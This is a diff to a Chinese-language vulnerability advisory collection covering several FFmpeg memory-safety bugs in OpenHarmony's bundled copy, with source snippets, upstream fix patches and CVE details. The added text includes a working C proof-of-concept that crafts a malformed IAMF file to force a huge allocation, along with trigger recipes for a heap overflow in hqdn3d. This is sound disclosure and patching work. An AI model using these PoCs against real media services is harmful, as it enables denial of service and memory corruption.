+        fprintf(stderr, "usage: %s demo | sample <file>\n", argv[0]);
+        return 2;
+    }
+
+    av_frame_free(&frame);
+    av_packet_free(&packet);
+    avcodec_free_context(&ctx);
+    return 0;
+}
+
+```
 
 **PoC 使用方法**：
 源级三侧对照：a) 上游 db05df9d/16b2049d 修复 diff（上游样本名 cfhd_transform2_output_width_oob.avi）；b) OH 检出 cfhd.c:969/1010 均无 lowpass_width*2 校验（修复前形态）；c) 与上游 n7.1.1 逐字节一致、官方清单含 7.1.1，两 diff 对 OH 检出 git apply --check 通过。运行级路径：按样本构造码流 ASan 构建下观测越界写。
@@ -717,7 +977,7 @@ CFHD transform-2 output width (lowpass_width*2) is stream-controlled and unbound
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavcodec
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -739,27 +999,11 @@ CFHD transform-2 output width (lowpass_width*2) is stream-controlled and unbound
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-回移上游修复（补丁见 `patches/ffmpeg_cfhd_transform2_width_oob.patch`）
+回移上游修复 db05df9d / 16b2049d：在 cfhd.c level-2 入口（L969/L1010）增加 lowpass_width*2 <= s->plane[plane].width 校验（与 L1052 的 level-3 既有校验一致），在写 subband[0] 前拒绝超宽 transform-2 输出。补丁见 cases/ffmpeg_cfhd_transform2_width_oob/patch.diff（镜像 patches/ffmpeg_cfhd_transform2_width_oob.patch）。
 
-**修复补丁**（`patches/ffmpeg_cfhd_transform2_width_oob.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavcodec/cfhd.c b/libavcodec/cfhd.c
 index 4d430e32efd94..128362ac62dcf 100644
@@ -821,10 +1065,21 @@ index 4d430e32efd94..128362ac62dcf 100644
 | 关键行号 | [106] |
 | CVE 编号 | CVE-2026-70628 |
 | CWE 分类 | CWE-190 (leading to CWE-787) |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 解析器容量计算整数溢出后越界写 |
 
-> 源码片段：见 `libavcodec/dvbsub_parser.c`（关键行号 [106]）。源码级证据记录：dvbsub_parse() capacity guard at line 106 is still the signed-overflow-prone three-term form 'buf_size - buf_pos + pc->packet_index > PARSE_BUF_SIZE'; upstream one-line rewrite applies clean to OH checkout (git apply --check pass 2026-09-22)
+> 源码片段（`libavcodec/dvbsub_parser.c` 关键行号 [106]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+            }
+        }
+    }
+
+    if (buf_size - buf_pos + pc->packet_index > PARSE_BUF_SIZE)
+        return buf_size;
+
+/* if not currently in a packet, pass data */
+    if (pc->in_packet == 0)
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -850,13 +1105,13 @@ DVB subtitle parser capacity guard adds three attacker-influenced ints and can s
 
 无运行级 PoC（原因如上）；证据为三侧源码对照（上游已修 diff /
 OH 检出修复前形态逐行对应 / 官方受影响清单含基线版本），附件
-`patches/ffmpeg_dvbsub_parser_capacity_overflow.patch` 为可直接应用的修复（git apply --check 通过）。
+patch.diff 为可直接应用的修复（git apply --check 通过）。
 
 五、修复及缓解措施建议：
 
 回移上游修复 93f2a525：dvbsub_parse() 容量守卫改为
 "buf_size - buf_pos > PARSE_BUF_SIZE - pc->packet_index"（附件
-`patches/ffmpeg_dvbsub_parser_capacity_overflow.patch` 即上游原文，对 OH 检出直接适用）。单行等价改写，
+patch.diff 即上游原文，对 OH 检出直接适用）。单行等价改写，
 无行为回归风险。
 
 ### 3. PoC 源代码
@@ -956,7 +1211,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavcodec
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -978,30 +1233,14 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 93f2a525：dvbsub_parse() 容量守卫改为
 "buf_size - buf_pos > PARSE_BUF_SIZE - pc->packet_index"（附件
-`patches/ffmpeg_dvbsub_parser_capacity_overflow.patch` 即上游原文，对 OH 检出直接适用）。单行等价改写，
+patch.diff 即上游原文，对 OH 检出直接适用）。单行等价改写，
 无行为回归风险。
 
-**修复补丁**（`patches/ffmpeg_dvbsub_parser_capacity_overflow.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavcodec/dvbsub_parser.c b/libavcodec/dvbsub_parser.c
 index 4527e4dd75624..a93f39bfe034a 100644
@@ -1019,8 +1258,6 @@ index 4527e4dd75624..a93f39bfe034a 100644
 
 ```
 
-补丁文件：`patches/ffmpeg_dvbsub_parser_capacity_overflow.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-floodfill-point-stack-oob
@@ -1034,10 +1271,21 @@ index 4527e4dd75624..a93f39bfe034a 100644
 | 关键行号 | [274] |
 | CVE 编号 | CVE-2026-65705 |
 | CWE 分类 | CWE-787 |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 点栈索引越界，栈越界读写 |
 
-> 源码片段：见 `libavfilter/vf_floodfill.c`（关键行号 [274]）。源码级证据记录：config_input allocates s->points = av_calloc(inlink->w * inlink->h, 4 * sizeof(Points)) once; filter_frame pushes points with frame->width/height bounds — OOB write when frame exceeds config size. Upstream diff applies clean
+> 源码片段（`libavfilter/vf_floodfill.c` 关键行号 [274]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+       }
+    }
+
+    s->front = s->back = 0;
+    s->points = av_calloc(inlink->w * inlink->h, 4 * sizeof(Points));
+    if (!s->points)
+        return AVERROR(ENOMEM);
+
+    return 0;
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -1066,13 +1314,13 @@ Flood-fill point stack is allocated for the configured link size (with 4x slack)
 
 见附件 poc_floodfill.c 与对照.txt 的运行尝试记录（未触发的参数
 组合与原因分析如实呈现）；证据主体为三侧源码对照与同族运行级
-类比，`patches/ffmpeg_floodfill_point_stack_oob.patch` 为可直接应用的修复。
+类比，附件 patch.diff 为可直接应用的修复。
 
 五、修复及缓解措施建议：
 
 回移上游修复 24c322fd：点栈分配移至 filter_frame 按当前帧尺寸
 动态进行（points_size 跟踪 + av_fast_malloc + av_size_mult 溢出
-检查），config_input 不再预分配（`patches/ffmpeg_floodfill_point_stack_oob.patch` 即上游原文，
+检查），config_input 不再预分配（附件 patch.diff 即上游原文，
 对 OH 检出直接适用）。临时缓解：避免在包含 floodfill 的滤镜图
 中处理分辨率动态增大的不可信输入。
 
@@ -1172,7 +1420,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavfilter
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -1194,31 +1442,15 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 24c322fd：点栈分配移至 filter_frame 按当前帧尺寸
 动态进行（points_size 跟踪 + av_fast_malloc + av_size_mult 溢出
-检查），config_input 不再预分配（`patches/ffmpeg_floodfill_point_stack_oob.patch` 即上游原文，
+检查），config_input 不再预分配（附件 patch.diff 即上游原文，
 对 OH 检出直接适用）。临时缓解：避免在包含 floodfill 的滤镜图
 中处理分辨率动态增大的不可信输入。
 
-**修复补丁**（`patches/ffmpeg_floodfill_point_stack_oob.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavfilter/vf_floodfill.c b/libavfilter/vf_floodfill.c
 index 6d89963e71582..e569d5f586352 100644
@@ -1269,8 +1501,6 @@ index 6d89963e71582..e569d5f586352 100644
 
 ```
 
-补丁文件：`patches/ffmpeg_floodfill_point_stack_oob.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-hqdn3d-dynamic-size-oob
@@ -1284,16 +1514,26 @@ index 6d89963e71582..e569d5f586352 100644
 | 关键行号 | [98] |
 | CVE 编号 | CVE-2026-66036 |
 | CWE 分类 | CWE-122 |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 动态尺寸变化后按旧尺寸访问，堆越界 |
 
-> 源码片段：见 `libavfilter/vf_hqdn3d.c`（关键行号 [98]）。源码级证据记录：7.1.1 filter_frame has no size check at all (upstream added an EINVAL guard only after 7.1.1, then full dynamic support in the fix); config_input allocates s->line[i] = av_malloc_array(inlink->w) while do_denoise uses AV_CEIL_RSHIFT(in->width/height)
+> 源码片段（`libavfilter/vf_hqdn3d.c` 关键行号 [98]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    /* First line has no top neighbor. Only left one for each tmp and
+     * last frame */
+    pixel_ant = LOAD(0);
+    for (x = 0; x < w; x++) {
+        line_ant[x] = tmp = pixel_ant = lowpass(pixel_ant, LOAD(x), spatial, depth);
+        frame_ant[x] = tmp = lowpass(frame_ant[x], tmp, temporal, depth);
+        STORE(x, tmp);
+    }
+
+```
 
 ### 2. 漏洞详细描述
 
 hqdn3d denoise line buffers are allocated for the configured link width, but denoise runs with the frame's own dimensions; a frame with larger dimensions writes past the line buffers (heap OOB write).
 
-**触发条件**：push a larger frame through a graph containing hqdn3d; direct trigger via buffersrc pass-through (no link mutation needed — more natural than CVE-2026-66041)
+**触发条件**：滤镜图包含 hqdn3d 去噪滤镜，输入为尺寸在 config_input 后增大的变尺寸帧序列（如 64x64 后接 512x512）；assert-level=0（oss-fuzz 条件）下进入越界写，默认构建先在 av_assert1 abort。
 
 **影响路径**：前提条件：产品/应用使用 ffmpeg 滤镜图且包含 hqdn3d 去噪滤镜
 （常用视频处理链），输入为不可信媒体（转码/滤镜服务场景典型）。
@@ -1424,13 +1664,13 @@ int main(int argc, char **argv)
 ```
 
 **PoC 使用方法**：
-运行级（ASan）：./poc_orig：buffer→hqdn3d→buffersink，第 1 帧 64x64 排空后直推 512x512 帧 → ASan heap-buffer-overflow WRITE size 2（写点 denoise_spatial vf_hqdn3d.c:98，越界 config_input 分配的 128 字节行缓冲末尾，退出码 1）；git apply `patches/ffmpeg_hqdn3d_dynamic_size_oob.patch` 重建 → 变尺寸帧被拒绝（'Frame size changed without filter graph reinitialization'，修复生效，退出码 0）；control（两帧均 64x64）两侧正常（无回归）。
+运行级（ASan）：./poc_orig：buffer→hqdn3d→buffersink，第 1 帧 64x64 排空后直推 512x512 帧 → ASan heap-buffer-overflow WRITE size 2（写点 denoise_spatial vf_hqdn3d.c:98，越界 config_input 分配的 128 字节行缓冲末尾，退出码 1）；git apply patch.diff 重建 → 变尺寸帧被拒绝（'Frame size changed without filter graph reinitialization'，修复生效，退出码 0）；control（两帧均 64x64）两侧正常（无回归）。
 
 ### 4. 影响分析
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavfilter
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -1452,33 +1692,17 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 推荐回移上游 5d7112c（filter_frame 检测帧尺寸变化后重跑
 config_input 重新分配行缓冲、输出按帧尺寸分配，并将 hqdn3d 加入
-avfilter.c 动态尺寸白名单）。短期可先落`patches/ffmpeg_hqdn3d_dynamic_size_oob.patch` 的窄化防御
+avfilter.c 动态尺寸白名单）。短期可先落附件 patch.diff 的窄化防御
 （filter_frame 校验帧尺寸与链路尺寸不一致即拒绝该帧，等价于上游
 中间版本的安全语义，已验证无回归）。临时缓解：避免在包含 hqdn3d
 的滤镜图中处理不可信变尺寸流；对不可信输入的滤镜处理置于资源
 受限环境。
 
-**修复补丁**（`patches/ffmpeg_hqdn3d_dynamic_size_oob.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 --- a/libavfilter/vf_hqdn3d.c
 +++ b/libavfilter/vf_hqdn3d.c
@@ -1500,8 +1724,6 @@ avfilter.c 动态尺寸白名单）。短期可先落`patches/ffmpeg_hqdn3d_dyna
 
 ```
 
-补丁文件：`patches/ffmpeg_hqdn3d_dynamic_size_oob.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-iamf-count-label-dos
@@ -1511,14 +1733,26 @@ avfilter.c 动态尺寸白名单）。短期可先落`patches/ffmpeg_hqdn3d_dyna
 | 项目 | 值 |
 |---|---|
 | 组件 | third_party/ffmpeg |
-| 源码文件 | iamf_parse.c |
-| 关键行号 | 864 |
+| 源码文件 | libavformat/iamf_parse.c |
+| 关键行号 | [864, 865] |
 | CVE 编号 | CVE-2026-66037 |
 | CWE 分类 | CWE-400 (unbounded allocation DoS) |
-| 严重程度 | Medium（CVSS 3.1 基础分 6.5，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 按帧内计数无界分配，仅造成拒绝服务 |
 
-> 源码片段：见 `iamf_parse.c`（关键行号 864）。源码级证据记录：iamf_parse.c:864: count_label = ffio_read_leb(pbc) then av_calloc with no remaining-bytes check; upstream diff applies clean
+> 源码片段（`libavformat/iamf_parse.c` 关键行号 [864, 865]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+        goto fail;
+    }
+    mix_presentation->cmix = mix;
+
+    mix_presentation->count_label = ffio_read_leb(pbc);
+    mix_presentation->language_label = av_calloc(mix_presentation->count_label,
+                                                 sizeof(*mix_presentation->language_label));
+    if (!mix_presentation->language_label) {
+        mix_presentation->count_label = 0;
+        ret = AVERROR(ENOMEM);
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -1530,21 +1764,131 @@ IAMF mix_presentation OBU: count_label taken from stream leb128 and used directl
 
 ### 3. PoC 源代码
 
-> ⚠️ 本案 PoC 为源码级对照验证，无可执行触发器（原因见下）
+```c
+/*
+ * CVE-2026-66037 运行验证 PoC — third_party/ffmpeg IAMF count_label 无界分配
+ *
+ * 等价性：OH third_party_ffmpeg(0a0c4dd33c) 的 libavformat/iamf_parse.c 与
+ * 上游 n7.1.1 逐字节一致（case.json oh_source.equivalence），本 PoC 在该
+ * 基线构建（上游 n7.1.1 同码）上执行，结论直接代表 OH 组件。上游修复
+ * 86708357d126 为 count_label 增加对剩余输入字节的校验。
+ *
+ * 触发原理：iamf_parse.c:862-865，mix_presentation OBU 的 count_label 由
+ * ffio_read_leb 直接读入并 av_calloc(count_label, 8)，无
+ * "count_label > 剩余输入字节数" 约束——攻击者以 8 字节流声明 2^56 量级
+ * 标签数，触发无界分配（oss-fuzz 口径：unbounded allocation DoS）。
+ *
+ * PoC 在运行时自生成畸形 .iamf（IA Sequence Header OBU + Mix Presentation
+ * OBU），无需外部样本：
+ *   OBU1: type=31(0xF8) size=6 payload='iamf'+profile 两字节
+ *   OBU2: type=2 (0x10) payload= mix_presentation_id(leb=1) + count_label(leb)
+ *         trigger: count_label = 0x0FFFFFFF（声明 2.68 亿标签、剩余输入 0 字节，
+ *                  申请 ~2GB，位于 av_malloc 内部 INT_MAX 上限之下、可被
+ *                  ASan max_allocation_size_mb 上限定点拦截）
+ *         control: count_label = 1 + 'en' 标签
+ *
+ * 判读：
+ *   trigger + ASAN_OPTIONS=max_allocation_size_mb=1024
+ *     -> "requested allocation size 2147483640 exceeds ..." 硬报告，栈帧指向
+ *        iamf_parse.c:865（av_calloc(count_label) 行）——无界分配被定点观测
+ *        （声明量仅受 8 字节 leb128 上限约束，与剩余输入无关即缺陷本体）；
+ *   无 ASan 时 trigger 在内存上限（ulimit -v / 容器限额）下表现为瞬时
+ *        OOM/ENOMEM；
+ *   control 的 Mix Presentation OBU 解析通过（随后因描述符-only 文件缺
+ *   音频帧 OBU 以 EOF 收场，属预期），证明差异仅来自 count_label 畸形值。
+ *
+ * 用法：./poc_iamf trigger|control <输出.iamf>
+ */
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include "libavformat/avformat.h"
+
+static void put_leb128(FILE *f, uint64_t v)
+{
+    do {
+        uint8_t b = v & 0x7f;
+        v >>= 7;
+        if (v) b |= 0x80;
+        fputc(b, f);
+    } while (v);
+}
+
+static void obu_header(FILE *f, unsigned type, uint64_t payload_size)
+{
+    fputc((int)((type << 3) & 0xff), f); /* redundant=0 trimming=0 ext=0 */
+    put_leb128(f, payload_size);
+}
+
+int main(int argc, char **argv)
+{
+    if (argc != 3 || (strcmp(argv[1], "trigger") && strcmp(argv[1], "control"))) {
+        fprintf(stderr, "usage: %s trigger|control <out.iamf>\n", argv[0]);
+        return 2;
+    }
+    int control = !strcmp(argv[1], "control");
+
+    FILE *f = fopen(argv[2], "wb");
+    if (!f) { perror("fopen"); return 3; }
+
+    /* IA Sequence Header OBU: payload = 'iamf' + primary/ additional profile */
+    obu_header(f, 31, 6);
+    fwrite("iamf", 1, 4, f);
+    fputc(0x00, f);
+    fputc(0x00, f);
+
+    /* Mix Presentation OBU */
+    if (control) {
+        unsigned char body[16];
+        size_t n = 0;
+        body[n++] = 0x01;                 /* mix_presentation_id = 1 */
+        body[n++] = 0x01;                 /* count_label = 1 */
+        body[n++] = (unsigned char)'e';   /* language label "en" */
+        body[n++] = (unsigned char)'n';
+        body[n++] = 0x00;                 /* string 以 0 终止（label_string 口径）*/
+        body[n++] = 0x01;                 /* annotation "x" */
+        body[n++] = (unsigned char)'x';
+        body[n++] = 0x00;
+        body[n++] = 0x00;                 /* nb_submixes = 0 */
+        obu_header(f, 2, n);
+        fwrite(body, 1, n, f);
+    } else {
+        /* mix_presentation_id(1) + count_label leb128(4 字节编码 0x0FFFFFFF) + 尾部截断 */
+        obu_header(f, 2, 5);
+        fputc(0x01, f);
+        put_leb128(f, 0x0FFFFFFFULL); /* FF FF FF 0F —— 2.68 亿标签，剩余输入 0 字节 */
+    }
+    fclose(f);
+    printf("case=iamf_%s file=%s written\n", argv[1], argv[2]);
+
+    /* 用 avformat 打开（iamf demuxer 的 header 阶段解析 Mix Presentation OBU） */
+    const AVInputFormat *fmt = NULL;
+    avformat_network_init();
+    fmt = av_find_input_format("iamf");
+    if (!fmt) { fprintf(stderr, "iamf demuxer not built\n"); return 4; }
+    AVFormatContext *ctx = NULL;
+    int ret = avformat_open_input(&ctx, argv[2], fmt, NULL);
+    if (ret < 0) {
+        printf("case=iamf_%s open_input_ret=%d (parse stopped)\n", argv[1], ret);
+        return 0;
+    }
+    printf("case=iamf_%s open_input=OK streams=%d\n", argv[1], ctx->nb_streams);
+    avformat_close_input(&ctx);
+    return 0;
+}
+
+```
 
 **PoC 使用方法**：
 源级三侧对照：a) 上游 8670835 修复 diff；b) OH iamf_parse.c:864 无剩余字节校验；c) 与 n7.1.1 逐字节一致、官方清单含 7.1.1、diff git apply --check 通过。运行级路径：构造极大 count_label 的 mix_presentation OBU，ulimit -v/容器内存上限下观测瞬时 OOM。
-
-**运行结果（2026-12-11，重建库）**：8 字节输入声明 `count_label = 0x0FFFFFFF`，ASan 报
-`requested allocation size 0x7ffffff8`（约 2 GiB）超出上限，栈帧落在 `iamf_parse` 的
-`av_calloc(count_label, …)`——无界分配与剩余输入字节数无关，缺陷本体得到运行时确认。
-日志：`tools/harness/repro/ffmpeg/evidence/iamf_trigger_asan.log`。
 
 ### 4. 影响分析
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavformat
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -1566,27 +1910,11 @@ IAMF mix_presentation OBU: count_label taken from stream leb128 and used directl
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-回移上游修复（补丁见 `patches/ffmpeg_iamf_count_label_dos.patch`）
+回移上游修复 8670835（2026-06-28）：读取 mix_presentation 的 count_label 后校验其不超过剩余输入可容纳的标签数（count_label > (len - avio_tell(pbc)) 等）后再 av_calloc，畸形 OBU 直接返回错误。补丁见 cases/ffmpeg_iamf_count_label_dos/patch.diff（镜像 patches/ffmpeg_iamf_count_label_dos.patch）。
 
-**修复补丁**（`patches/ffmpeg_iamf_count_label_dos.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavformat/iamf_parse.c b/libavformat/iamf_parse.c
 index d74a8677d68d5..4c2df2c9e686d 100644
@@ -1620,10 +1948,19 @@ index d74a8677d68d5..4c2df2c9e686d 100644
 | 关键行号 | [121] |
 | CVE 编号 | CVE-2026-66038 |
 | CWE 分类 | CWE-908 |
-| 严重程度 | Medium（CVSS 3.1 基础分 6.5，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N`） |
-| 评级依据 | 短解压后尾部未清零，泄露堆内容 |
 
-> 源码片段：见 `libavcodec/lcldec.c`（关键行号 [121]）。源码级证据记录：mszh_decomp returns without zeroing destptr..destptr_end (~line 121); zlib_decomp short-inflation path returns without zeroing decomp_buf tail (~lines 155-156); upstream diff applies clean to OH checkout (git apply --check pass 2026-09-22)
+> 源码片段（`libavcodec/lcldec.c` 关键行号 [121]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+            }
+            maskbit = 0x80;
+        }
+    }
+
+    return destptr - destptr_bak;
+}
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -1650,12 +1987,12 @@ LCL/ZLIB video decoder leaves the not-decoded tail of decomp_buf uninitialized o
 
 无运行级 PoC（原因如上）；证据为三侧源码对照（上游已修 diff /
 OH 检出修复前形态逐行对应 / 官方受影响清单含基线版本），附件
-`patches/ffmpeg_lcldec_zlib_tail_disclosure.patch` 为可直接应用的修复（git apply --check 通过）。
+patch.diff 为可直接应用的修复（git apply --check 通过）。
 
 五、修复及缓解措施建议：
 
 回移上游修复 e7cbfd1c：mszh_decomp 与 zlib_decomp 的短解出返回
-路径补 memset 尾部清零（`patches/ffmpeg_lcldec_zlib_tail_disclosure.patch` 即上游原文，对 OH 检出
+路径补 memset 尾部清零（附件 patch.diff 即上游原文，对 OH 检出
 直接适用）。属低风险防御性修复，不改变正常解码行为。
 
 ### 3. PoC 源代码
@@ -1748,7 +2085,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavcodec
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -1770,29 +2107,13 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 e7cbfd1c：mszh_decomp 与 zlib_decomp 的短解出返回
-路径补 memset 尾部清零（`patches/ffmpeg_lcldec_zlib_tail_disclosure.patch` 即上游原文，对 OH 检出
+路径补 memset 尾部清零（附件 patch.diff 即上游原文，对 OH 检出
 直接适用）。属低风险防御性修复，不改变正常解码行为。
 
-**修复补丁**（`patches/ffmpeg_lcldec_zlib_tail_disclosure.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavcodec/lcldec.c b/libavcodec/lcldec.c
 --- a/libavcodec/lcldec.c
